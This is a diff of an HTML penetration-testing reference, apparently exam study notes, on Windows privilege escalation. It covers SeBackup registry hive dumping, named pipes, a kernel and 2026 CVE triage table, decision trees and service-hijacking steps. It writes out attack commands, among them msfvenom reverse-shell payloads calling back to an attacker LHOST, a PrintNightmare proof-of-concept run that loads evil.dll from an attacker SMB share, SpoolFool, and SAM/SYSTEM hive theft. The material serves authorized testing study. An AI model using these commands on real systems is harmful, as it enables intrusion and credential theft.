+dir "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp"</code></pre><p>For each PATH directory and startup folder, the question is the same as for a service binary: can a low-privilege user write there, and does a privileged process execute from there? Back up anything you replace and restore it when done.</p></details><details id="ref-13-11-sebackup-serestore-sensitive-file-access"><summary>🔐 13.12 SeBackup / SeRestore / Sensitive File Access</summary><p><b>Check:</b> SeBackupPrivilege or SeRestorePrivilege present and usable in the current token. <b>Read:</b> what protected material the privilege actually lets this process read or write. <b>Signal:</b> SAM, SYSTEM, SECURITY or shadow-copy content reachable — validate non-destructively first.</p><p><code>[WIN:BACKUP]</code></p><p>Relevant privileges:</p><pre class="ref-code"><code class="language-text">SeBackupPrivilege
 SeRestorePrivilege
 </code></pre><p>Investigate whether the context allows access to:</p><pre class="ref-code"><code class="language-text">SAM
 SYSTEM
@@ -14169,19 +14485,28 @@ NTDS.dit
 shadow copies
 protected application files
 registry hives
-</code></pre><p>The key is to understand the privilege's semantics rather than memorizing a single command. Validation commands (from 13.20 — repeated here because 13.7 points at this section for SeBackup validation):</p><pre class="ref-code"><code class="language-powershell"># SeBackup — save the local hives (NTDS.dit is DC-only; skip it here):
+</code></pre><p>The key is to understand the privilege's semantics rather than memorizing a single command. Validation commands (from 13.7 — repeated here because 13.7 points at this section for SeBackup validation):</p><pre class="ref-code"><code class="language-powershell"># SeBackup — save the local hives (NTDS.dit is DC-only; skip it here):
 whoami /priv | findstr SeBackup  # present ≠ ENABLED — a disabled privilege makes reg save fail with access denied
 reg save HKLM\SAM C:\Windows\Temp\SAM
 reg save HKLM\SYSTEM C:\Windows\Temp\SYSTEM
 reg save HKLM\SECURITY C:\Windows\Temp\SECURITY
 # Then transfer SAM/SYSTEM/SECURITY to Kali (see §15) for secretsdump.
-# SeRestore — validate NON-destructively first (see 13.20): write a test file
+# SeRestore — validate NON-destructively first (see 13.7): write a test file
 # to a protected path and confirm it lands, before touching any system binary.
-# SeDebug — see 13.20 (privilege::debug inside Mimikatz, non-LSASS test first).</code></pre></details><details id="ref-13-12-kernel-driver-cve-triage"><summary>💣 13.12 Kernel / Driver CVE Triage</summary><blockquote><p>✅ <strong>MANUAL EXPLOITATION MAY BE EXAM-COMPATIBLE</strong> · ! LAST RESORT · <code>[REQ:LOCAL_SHELL] [REQ:EXACT_BUILD] [REQ:CONFIG] [REQ:SAFE_RECOVERY]</code></p></blockquote><p><code>[WIN:KERNEL]</code></p><pre class="ref-code"><code class="language-cmd">systeminfo
+# SeDebug — see 13.7 (privilege::debug inside Mimikatz, non-LSASS test first).</code></pre></details><details id="ref-13-5-named-pipes-ipc"><summary>🔌 13.13 Named Pipes / IPC</summary><p><b>Check:</b> pipe name, owning process, its account, security descriptor and client or server role. <b>Read:</b> a pipe name alone proves nothing. <b>Signal:</b> a privileged process accepting client-controlled interaction with impersonation behaviour you can trigger.</p><p><code>[WIN:PIPE]</code></p><pre class="ref-code"><code class="language-cmd">dir \\.\pipe\
+</code></pre><p>PowerShell:</p><pre class="ref-code"><code class="language-powershell">Get-ChildItem \\.\pipe\
+</code></pre><p>Investigate:</p><ul><li>[ ] Pipe name</li><li>[ ] Owning process</li><li>[ ] Security descriptor</li><li>[ ] Client/server role</li><li>[ ] Impersonation</li><li>[ ] Privileged service account</li><li>[ ] Triggerable privileged operation</li></ul><p>Use Procmon/Process Explorer to correlate pipe activity with processes. Pipe NAME alone cannot prove a privesc path — correlate before claiming a finding:</p><pre class="ref-code"><code class="language-powershell"># Correlate each interesting pipe with its owning process and security descriptor:
+# Sysinternals PipeList (pipelist.exe) shows pipe name + instances; handle.exe
+# maps a pipe to its owning PID; Process Explorer shows the pipe's process.
+# Without one of those, record the pipe name as "listed only — owner/PID/SD unknown".
+handle.exe -a 2&gt;$null | Select-String '\\.\pipe\'  # no -p PID: lists ALL pipes with their PIDs, then filter
+Get-Process | Select-Object Id,ProcessName,Path | Sort-Object ProcessName
+# A pipe is only a candidate when you can state: owning process + its account +
+# security descriptor + client/server role + impersonation behaviour.</code></pre></details><details id="ref-13-12-kernel-driver-cve-triage"><summary>💣 13.14 Kernel / Driver CVE Triage &amp; 2026 CVE Reference</summary><p><b>Check:</b> exact build, patch level, architecture and installed third-party drivers, last. <b>Read:</b> a CVE title does not tell you LOCAL versus REMOTE — fill the context card. <b>Signal:</b> exact affected build plus reachable component plus a stable reproducer, after configuration paths are exhausted.</p><blockquote><p>✅ <strong>MANUAL EXPLOITATION MAY BE EXAM-COMPATIBLE</strong> · ! LAST RESORT · <code>[REQ:LOCAL_SHELL] [REQ:EXACT_BUILD] [REQ:CONFIG] [REQ:SAFE_RECOVERY]</code></p></blockquote><p><code>[WIN:KERNEL]</code></p><pre class="ref-code"><code class="language-cmd">systeminfo
 powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn,Description"
 # -First 20 (not 10): a recent patch can be missed by a First-10 cut. This
-# section is the canonical kernel/driver triage — 13.16 and 13.22 cross-reference
-# it instead of re-listing these commands.
+# this section is the canonical kernel/driver triage — commands are
+# listed once, here.
 # driverquery /v dumps EVERY driver verbosely — filter for unsigned/third-party:
 Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.IsSigned -eq $false} | Select-Object DeviceName,DriverVersion,Manufacturer
 Get-CimInstance Win32_PnPSignedDriver | Where-Object {$_.Manufacturer -notmatch 'Microsoft'} | Select-Object DeviceName,DriverVersion,Manufacturer
@@ -14203,7 +14528,49 @@ Exploit prerequisites
 Mitigations
   ↓
 Public PoC
-</code></pre><p>Use Microsoft MSRC + NVD + vendor advisories.</p></details><details id="ref-13-13-2026-windows-ad-cve-reference-validate-before-use"><summary>📌 13.13 2026 Windows / AD CVE Reference --- Validate Before Use</summary><p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Rule: the product area in a CVE title does <strong>not</strong> tell you LOCAL vs REMOTE. Fill the CVE Context Card before acting. <strong>CVE-2026-26128 is LOCAL EoP (authorized low-priv attacker), not remote SMB RCE; port 445 alone is not a prerequisite.</strong></p><p><b>Triage only — verify before use.</b> The 47288 and 55001 rows still have no date, CVSS or fixed build in this file; the other rows now carry CVSS + publication month (verified 30 Nov 2026 against NVD/MSRC). Fixed KB/build per OS and PoC status still need MSRC/NVD confirmation on the target.</p><p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> e.g. 10.0.26100.7979 and 10.0.17763.8511. Check on the target: <code>systeminfo | findstr Build; Get-HotFix</code> — if the build is at or above the fixed build, the CVE is patched and the row is closed.</p><table><thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist action</th></tr></thead><tbody><tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — not remote SMB RCE; port 445 alone is not a prerequisite. Verify build ≥ fixed (e.g. Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). No public PoC at publication.</td></tr><tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC; one KB cannot cover Win10/11/Server). PoC status not recorded — check NVD.</td></tr><tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC); mechanism not stated in the MSRC summary — check NVD. PoC status not recorded. (Distinct from 62766: different CVE and mechanism, same CVSS 7.0.)</td></tr><tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC). PoC status not recorded — check NVD.</td></tr><tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Verify build vs Sep 2026 rollup; fixed build — check MSRC.</td></tr><tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Check adjacent-network prerequisites — adjacent = attacker on a network adjacent to the target (same subnet/VLAN), not internet-remote. No date, CVSS or fixed build found — check MSRC/NVD.</td></tr><tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Check certificate-service configuration; see the §9.7B Certighost card in the AD file (04-active-directory.html). Fixed build — check MSRC.</td></tr><tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>No description, CWE, date, affected/fixed build or check exists for this CVE in this file. Check MSRC/NVD before use; do not treat the row as a working path. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr></tbody></table><p>Primary sources:</p><ul><li><a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li><li><a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li></ul><blockquote><p>Keep this as a triage index. Do not infer exploitability from a CVE title.</p></blockquote></details><details id="ref-13-14-windows-privesc-decision-tree"><summary>★ 13.14 Windows PrivEsc Decision Tree</summary><p><code>[WIN:TREE]</code></p><pre class="ref-code"><code class="language-text">LOW PRIV USER
+</code></pre><p>Use Microsoft MSRC + NVD + vendor advisories.</p><span id="ref-13-22-windows-kernel-cves"></span><h3>Windows Kernel CVEs</h3><pre class="ref-code"><code class="language-powershell"># ── CHECK PATCH LEVEL FIRST — KERNEL/CVE IS LAST RESORT ──
+# Confirm exact build + installed hotfixes (Get-HotFix above) BEFORE any
+# PoC. A version match alone does not prove exploitability, and a
+# kernel/driver PoC can crash the host — open a second shell and save
+# proof first. Get-HotFix only: WMIC is deprecated/absent on newer Windows.
+systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
+
+# ── WATSON / SHERLOCK ──
+# See 13.2 for the automated pass (Watson) and 13.2 for the manual checks —
+# not re-listed here. Sherlock is DEPRECATED and unmaintained — use Watson /
+# PrivescCheck instead. If you must run it, dot-source a local copy only
+# (never IEX over plain HTTP) and check its hash first:
+#   &amp; { . .\Sherlock.ps1; Find-AllVulns }
+
+# ── KEY EXPLOITS ──
+# $TARGET = the host under test (target IP from the enumeration notes):
+#   export TARGET='<target-ip>'   (Kali) — $TARGET is used below and in the AD chain.
+# MS16-032 — Win7-10 / 2008-2012R2:
+# Download/dot-source the script FIRST — Invoke-MS16032 does not exist until
+# the MS16-032 script is on the target and dot-sourced (transfer it, §15.2):
+#   &amp; { . .\Invoke-MS16032.ps1 }
+Invoke-MS16032 -Application cmd.exe -commandline "/c whoami"  # validate primitive first; avoid persistent account creation
+
+# CVE-2021-1675 / CVE-2021-34527 — PrintNightmare: REMOTE / AD path, NOT
+# local privesc. It attacks the Print Spooler on a remote host/DC — run it
+# from the AD chain, not as a local kernel exploit. Verify exact affected
+# build, patches, and Spooler state first:
+# PrintNightmare needs the PoC script AND an SMB share serving evil.dll — neither
+# exists yet in this section. Download CVE-2021-1675.py first, then set up the
+# share (§15.1: impacket-smbserver share /tmp/share) and create evil.dll:
+#   msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/share/evil.dll
+python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\share\evil.dll"  # omit :password; prefer the PoC's interactive prompt
+
+# CVE-2020-0796 — SMBGhost (Win10 1903/1909 — not 2004+):
+# Local LPE only (not remote — don't confuse versions)
+
+# CVE-2022-21999 — SpoolFool (Win10/Server with Print Spooler):
+# Create evil.dll first (it was never created in this section):
+#   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/evil.dll
+#   Transfer it to the target (§15.2) next to SpoolFool.exe, then:
+.\SpoolFool.exe -dll evil.dll
+</code></pre><span id="ref-13-13-2026-windows-ad-cve-reference-validate-before-use"></span><h3>2026 Windows / AD CVE Reference --- Validate Before Use</h3><p><span class="v16-ref-tier v16-ref-cond">● CONDITIONAL</span> Rule: the product area in a CVE title does <strong>not</strong> tell you LOCAL vs REMOTE. Fill the CVE Context Card before acting. <strong>CVE-2026-26128 is LOCAL EoP (authorized low-priv attacker), not remote SMB RCE; port 445 alone is not a prerequisite.</strong></p><p><b>Triage only — verify before use.</b> The 47288 and 55001 rows still have no date, CVSS or fixed build in this file; the other rows now carry CVSS + publication month (verified 30 Nov 2026 against NVD/MSRC). Fixed KB/build per OS and PoC status still need MSRC/NVD confirmation on the target.</p><p><b>CVE-2026-26128 — fixed builds (10 Mar 2026 KBs):</b> e.g. 10.0.26100.7979 and 10.0.17763.8511. Check on the target: <code>systeminfo | findstr Build; Get-HotFix</code> — if the build is at or above the fixed build, the CVE is patched and the row is closed.</p><table><thead><tr><th>CVE</th><th>Area</th><th>CVSS · Date</th><th>Checklist action</th></tr></thead><tbody><tr><td>CVE-2026-26128</td><td>Windows SMB Server</td><td>7.8 · 10 Mar 2026</td><td><b>LOCAL EoP</b> (improper auth, CWE-287) — not remote SMB RCE; port 445 alone is not a prerequisite. Verify build ≥ fixed (e.g. Win11 24H2 10.0.26100.7979; Win10 1809 10.0.17763.8511). No public PoC at publication.</td></tr><tr><td>CVE-2026-62752</td><td>Windows Kerberos</td><td>7.8 · Aug 2026</td><td>LOCAL EoP, heap-based buffer overflow, authorized attacker. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC; one KB cannot cover Win10/11/Server). PoC status not recorded — check NVD.</td></tr><tr><td>CVE-2026-62773</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC); mechanism not stated in the MSRC summary — check NVD. PoC status not recorded. (Distinct from 62766: different CVE and mechanism, same CVSS 7.0.)</td></tr><tr><td>CVE-2026-62766</td><td>Windows Kerberos</td><td>7.0 · Aug 2026</td><td>LOCAL EoP, <b>double free</b>. Verify build vs the Aug 2026 rollup for your OS (per-OS KB — check MSRC). PoC status not recorded — check NVD.</td></tr><tr><td>CVE-2026-27912</td><td>Windows Kerberos</td><td>8.0 · Sep 2026</td><td>"ResetNightmare" LOCAL EoP. Verify build vs Sep 2026 rollup; fixed build — check MSRC.</td></tr><tr><td>CVE-2026-47288</td><td>Windows Kerberos</td><td><b>UNVERIFIED</b></td><td>Check adjacent-network prerequisites — adjacent = attacker on a network adjacent to the target (same subnet/VLAN), not internet-remote. No date, CVSS or fixed build found — check MSRC/NVD.</td></tr><tr><td>CVE-2026-54121</td><td>AD CS</td><td>8.8 · Aug 2026</td><td>"Certighost" AD CS EoP. Check certificate-service configuration; see the §9.7B Certighost card in the AD file (04-active-directory.html). Fixed build — check MSRC.</td></tr><tr><td>CVE-2026-55001</td><td>Active Directory</td><td><b>UNVERIFIED</b></td><td>No description, CWE, date, affected/fixed build or check exists for this CVE in this file. Check MSRC/NVD before use; do not treat the row as a working path. <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-55001" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-55001 ↗</a></td></tr></tbody></table><p>Primary sources:</p><ul><li><a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li><li><a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li></ul><blockquote><p>Keep this as a triage index. Do not infer exploitability from a CVE title.</p></blockquote></details><details id="ref-13-14-windows-privesc-decision-tree"><summary>★ 13.15 Windows PrivEsc Decision Tree --- 60-Second Triage Pass</summary><p><b>Use:</b> after the baseline, walk the vectors in order and park any branch missing privileged context, control or trigger. Re-run the tree after every identity change.</p><p><code>[WIN:TREE]</code></p><pre class="ref-code"><code class="language-text">LOW PRIV USER
     ↓
 whoami /priv + groups
     ↓
@@ -14217,7 +14584,7 @@ Scheduled Tasks
     ↓
 Named Pipes / IPC (unified desk step 8)
     ↓
-Writable Files / Directories + Registry / Autoruns / AlwaysInstallElevated (unified desk step 9; 13.18 — BOTH hives must be 0x1)
+Writable Files / Directories + Registry / Autoruns / AlwaysInstallElevated (unified desk step 9; 13.5 — BOTH hives must be 0x1)
     ↓
 DLL / EXE / PATH Hijacking
     ↓
@@ -14229,7 +14596,7 @@ Drivers / Kernel CVE
 # Order note: this tree follows the unified 12-step desk order — credentials
 # (step 4) before privilege (step 5) before services (step 6), pipes at step 8,
 # writable/registry together at step 9.
-</code></pre></details><details id="ref-13-15-windows-practical-attack-trees-finding-validation-path"><summary>➜ 13.15 Windows Practical Attack Trees --- Finding → Validation → Path</summary><p><code>[WIN:TREE]</code></p><p>Use these after the Windows 60-second pass. Prioritize a path only when you can identify <strong>privileged context + controllable object + trigger</strong>.</p><h3>Priority rule</h3><pre class="ref-code"><code class="language-text">HIGH    = SYSTEM/admin execution + writable/configurable object + restart/trigger
+</code></pre></details><details id="ref-13-15-windows-practical-attack-trees-finding-validation-path"><summary>➜ 13.16 Windows Practical Attack Trees --- Finding → Validation → Path</summary><p><b>Use:</b> one tree per finding type. Prioritise only where privileged context, controllable object and trigger are all present, and validate identity after every step.</p><p><code>[WIN:TREE]</code></p><p>Use these after the Windows 60-second pass. Prioritize a path only when you can identify <strong>privileged context + controllable object + trigger</strong>.</p><h3>Priority rule</h3><pre class="ref-code"><code class="language-text">HIGH    = SYSTEM/admin execution + writable/configurable object + restart/trigger
 MEDIUM  = privilege/control exists but trigger or prerequisite is uncertain
 LOW     = product/build match only or scanner finding without confirmed control
 </code></pre><h4>Tree A — <code>SeImpersonatePrivilege</code> / <code>SeAssignPrimaryTokenPrivilege</code></h4><pre class="ref-code"><code class="language-text">whoami /priv
@@ -14432,373 +14799,13 @@ Stable public reproducer for same build?
 </code></pre><pre class="ref-code"><code class="language-cmd">systeminfo
 powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn"
 driverquery /v | findstr /I "&lt;driver&gt;"  # filter for the driver under test — the full verbose list floods the terminal
-REM Full triage: see ref-13-12-kernel-driver-cve-triage (13.12) — WMIC is
+REM Full triage: see ref-13-12-kernel-driver-cve-triage (13.14) — WMIC is
 REM deprecated/absent on newer Windows; use Get-HotFix / Get-CimInstance above.
 </code></pre><h3>Windows 10-second "worth pursuing?" test</h3><p>For every candidate, answer:</p><pre class="ref-code"><code class="language-text">1. Which privileged identity executes/owns the vulnerable action?
 2. What exact service/file/registry/task/token object can I control?
 3. Can I trigger it now or predict the natural trigger?
 4. What minimal identity/permission check proves the hypothesis?
-</code></pre><p>If <strong>privileged context + control + trigger</strong> are not all present, keep enumerating.</p></details><hr/><span id="ref-c5-i-have-a-windows-shell-what-now-privesc"></span><details id="ref-13-0-v16-windows-post-shell-workflow"><summary>Windows 13.0 Windows Post-Shell Workflow — Save, Read, Validate, Re-enumerate</summary><p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p><blockquote><p><strong>CORE:</strong> The purpose of this workflow is to prevent two common mistakes: running automated enumeration without reading it, and jumping to kernel/CVE exploitation before checking simpler privilege, credential, service and task paths.</p></blockquote><pre class="ref-code"><code class="language-text">WINDOWS SHELL
-  ↓
-BASELINE identity / privileges / OS / network
-  ↓
-QUICK FILESYSTEM TRIAGE (C:\, Users, Program Files, ProgramData)
-  ↓
-PRIVESCHECK / WINPEAS / SEATBELT → SAVE OUTPUT → READ IT
-  ↓
-CREDENTIALS / HISTORY / CONFIG / SAVED CREDS
-  ↓
-TOKEN PRIVILEGES
-  ↓
-SERVICES → TASKS → AUTORUNS / INSTALLER POLICY
-  ↓
-LOCAL-ONLY LISTENERS + NON-DEFAULT SOFTWARE / CUSTOM BINARIES
-  ↓
-EXACT HYPOTHESIS: privileged actor + controlled object + trigger
-  ↓
-VALIDATE → EXPLOIT
-  ↓
-NEW IDENTITY? START THIS LOOP AGAIN
-  ↓
-DRIVER / KERNEL / PATCH CVE LAST
-</code></pre><h3>Baseline</h3><pre class="ref-code"><code class="language-cmd">whoami /all
-hostname
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
-ipconfig /all
-route print
-netstat -ano
-net user %USERNAME%
-net localgroup administrators
-</code></pre><span id="ref-13-0-filesystem-triage"></span><h3>Fast filesystem triage</h3><pre class="ref-code"><code class="language-cmd">dir C:\ /a
-tree /F /A C:\Users
-dir "C:\Program Files"
-dir "C:\Program Files (x86)" 2&gt;nul
-dir C:\ProgramData /a
-</code></pre><p>Focus on non-default folders, other readable user profiles, application data, custom services, web roots, backup/config files and anything that explains an installed process/listener.</p><h3>Automated pass — output is evidence, not decoration</h3><pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
-# PowerUp (PowerSploit) — legacy supplementary checks
-powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PowerUp.ps1; Invoke-AllChecks }" | Tee-Object powerup.txt
-# Use the matching WinPEAS build: winpeasx64.exe on 64-bit, winpeasx86.exe
-# on 32-bit — check [System.Environment]::Is64BitOperatingSystem first.
-.\winpeasx64.exe -a -e | Tee-Object winpeas.txt
-.\Seatbelt.exe -group=all &gt; seatbelt.txt
-</code></pre><p>Read saved output in this order: credentials → privileges → services → tasks → registry/installer/autoruns → installed applications/internal listeners → patch/kernel suggestions.</p><p><strong>PowerUp note:</strong> PowerUp is part of the PowerSploit collection. Treat its output as leads, not proof; manually verify service permissions, writable paths, registry settings and trigger conditions before attempting privilege escalation.</p><h3>Credential pass</h3><pre class="ref-code"><code class="language-cmd">cmdkey /list
-reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
-for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" 2&gt;nul
-dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
-dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
-</code></pre><p>Also inspect service/application configuration under Program Files/ProgramData/AppData and readable profiles. A newly recovered credential must immediately enter the Credential Debt/fan-out workflow.</p><h3>Services and tasks</h3><pre class="ref-code"><code class="language-powershell">Get-CimInstance Win32_Service | Select-Object Name,StartName,State,StartMode,PathName
-schtasks /query /fo LIST /v
-Get-ScheduledTask | Select-Object TaskName,TaskPath,State
-</code></pre><p>For each candidate verify: privileged account → writable binary/config/directory/ACL → ability to start/restart/trigger (or a predictable natural trigger).</p><h3>Local-only listeners and software</h3><pre class="ref-code"><code class="language-powershell">Get-NetTCPConnection -State Listen | Sort-Object LocalPort | Format-Table LocalAddress,LocalPort,OwningProcess
-Get-Process | Select-Object Id,ProcessName,Path
-Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
-Get-ItemProperty HKLM:\Software\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
-</code></pre><p>If a service only listens on loopback, test it from the target itself and correlate the PID with the application/config. Do not ignore a high-value service merely because Kali cannot reach it directly.</p><h3>Re-enumeration trigger</h3><pre class="ref-code"><code class="language-text">NEW USER / NEW GROUP / ADMIN / SYSTEM / NEW CREDENTIAL / NEW ROUTE
-  → whoami /all again
-  → repeat credential visibility checks
-  → repeat listeners/services/tasks
-  → if domain joined, re-enumerate AD with the new identity
-</code></pre><h3>Kernel / driver / missing patch</h3><p>Last resort after the higher-signal configuration paths. Confirm exact build, architecture, patch level, driver/component, exploit prerequisites and crash/recovery plan before testing.</p></details><h2 id="ref-13-privilege-escalation-windows-every-vector">13. PRIVILEGE ESCALATION --- WINDOWS (EVERY VECTOR)</h2><details id="ref-13-16-automated-tools-run-these-first-2"><summary>⚙ 13.16 Automated Tools --- Manual Checks (see 13.1 for the automated pass)</summary><p><b>Do not rerun the automated pass from 13.1 here.</b> This section keeps only the manual checks that were in the duplicate 13.1 block (exact build/architecture, hotfixes, searchsploit triage). Watson notes live in 13.1; the local-file PowerUp form is in 13.0.</p><pre class="ref-code"><code class="language-powershell"># ── QUICK MANUAL CHECK (START HERE) ──
-whoami /priv
-whoami /groups
-net user $env:USERNAME
-net localgroup administrators
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version"
-# Exact version/build/architecture (PowerShell):
-Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber,OSArchitecture
-[System.Environment]::OSVersion.Version
-Get-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 20 HotFixID,InstalledOn
-# -First 20 everywhere (13.12 / 13.16 / 13.22 / Tree L): one sample size with a
-# reason — a recent patch can be missed by a First-10 cut.
-# Older Windows fallback: use Get-HotFix above — WMIC is deprecated/absent
-# on newer Windows, do not use wmic qfe.
-
-# ── OS VERSION / BUILD → KNOWN EXPLOIT CHECK ──
-# Use the exact OS edition, version, build, architecture and installed hotfixes.
-# Search for public CVEs/PoCs matching THIS build (not just "Windows").
-# Local Exploit-DB lookup, if searchsploit is available:
-searchsploit "CVE-2021-1675"  # by CVE/MS number, not by marketing version — Exploit-DB titles are keyed by CVE
-# Worked example — replace 10 1909 with THIS host's exact version/build from
-# systeminfo above. The literal <version/build> placeholder cannot be pasted.
-# Cross-check findings: https://www.exploit-db.com/
-# CVE/vendor advisories: https://msrc.microsoft.com/update-guide
-# Verify affected/fixed builds, required privileges, configuration and patch
-# status. A version match alone does NOT prove the host is exploitable.
-# Do not run a PoC until its prerequisites and impact are understood.
-
-# ── WINPEAS / POWERUP / SEATBELT / SHARPUP / WATSON ──
-# See 13.1 for the automated pass — do not rerun it here.
-# WinPEAS: use the matching build, winpeasx64.exe (64-bit) or
-# winpeasx86.exe (32-bit); check [System.Environment]::Is64BitOperatingSystem.
-# PowerUp: local-file dot-source only — see 13.0:
-#   &amp; { . .\PowerUp.ps1; Invoke-AllChecks }
-# Do NOT IEX-download PowerUp over plain HTTP. Sherlock is deprecated —
-# use Watson / PrivescCheck instead.
-</code></pre></details><details id="ref-13-17-service-exploits"><summary>🛤️ 13.17 Service Exploits</summary><pre class="ref-code"><code class="language-cmd">REM ── PRE-FLIGHT ────────────────────────────────────────────────
-REM Set on Kali first (real values, not placeholders):
-REM   export LHOST=$(ip -4 addr show tun0 2&gt;/dev/null | grep -oP "inet \K[0-9.]+" | head -n 1)
-REM   export LPORT=4444
-REM then: echo $LHOST $LPORT — every $LHOST/$LPORT below uses those values.
-REM ── UNQUOTED SERVICE PATH ────────────────────────────────────
-REM PowerShell (use Get-CimInstance, not WMIC/Get-WmiObject):
-Get-CimInstance Win32_Service | Where-Object {$_.PathName -notmatch '"' -and $_.PathName -match ' '} | Select Name,PathName,StartMode
-
-REM Example: C:\Program Files\Vulnerable App\service.exe
-REM Check icacls on EACH path segment first — a low-priv user usually cannot
-REM write C:\ root; place the payload at the FIRST writable segment:
-REM   icacls C:\ &amp;&amp; icacls "C:\Program Files" &amp;&amp; icacls "C:\Program Files\Vulnerable App"
-REM Try placing payload at: C:\Program Files\Vulnerable.exe
-REM msfvenom runs on KALI — it cannot write to a Windows path. Generate to a
-REM Kali path, transfer the file to the target (§15.2), then place it:
-REM   (Kali) msfvenom -p windows/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f exe -o /tmp/Program.exe
-REM   (target, after transfer) copy /y C:\Users\Public\Program.exe "C:\Program Files\Vulnerable.exe"
-sc start VulnService
-
-REM ── WEAK SERVICE PERMISSIONS ──────────────────────────────────
-.\accesschk.exe /accepteula -uwcqv Users VulnService &gt; accesschk.txt  # Users is a superset of Authenticated Users on a domain host — one scan suffices
-REM The bare `*` scanned ALL services with no output file — unsearchable. Scope
-REM to the service under test and save the output (accesschk.txt).
-REM If SERVICE_ALL_ACCESS or SERVICE_CHANGE_CONFIG:
-REM BACKUP FIRST — record the current config and copy the original binary:
-sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
-for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
-copy /y "%ORIGBIN%" C:\Windows\Temp\svc-orig.exe
-sc config VulnService binPath= "C:\Users\Public\shell.exe"
-sc stop VulnService &amp;&amp; sc start VulnService
-REM RESTORE when done (or if the service breaks) — LIVE commands, not comments:
-REM (pasting this block must actually restore; the old REM-commented version never ran)
-for /f "tokens=2*" %a in ('type C:\Windows\Temp\svc-backup.txt ^| findstr /C:"BINARY_PATH_NAME"') do set ORIGBIN=%b
-sc config VulnService binPath= "%ORIGBIN%"
-copy /y C:\Windows\Temp\svc-orig.exe "%ORIGBIN%"
-sc stop VulnService &amp;&amp; sc start VulnService
-
-REM ── WRITABLE SERVICE BINARY ────────────────────────────────────
-REM Get the REAL service path from sc qc first — C:\path\to\service.exe is a
-REM placeholder that cannot be pasted:
-sc qc VulnService
-icacls "&lt;PathName-from-sc-qc&gt;"
-REM If (W) write access — BACKUP FIRST, same as above:
-REM sc qc VulnService &gt; C:\Windows\Temp\svc-backup.txt
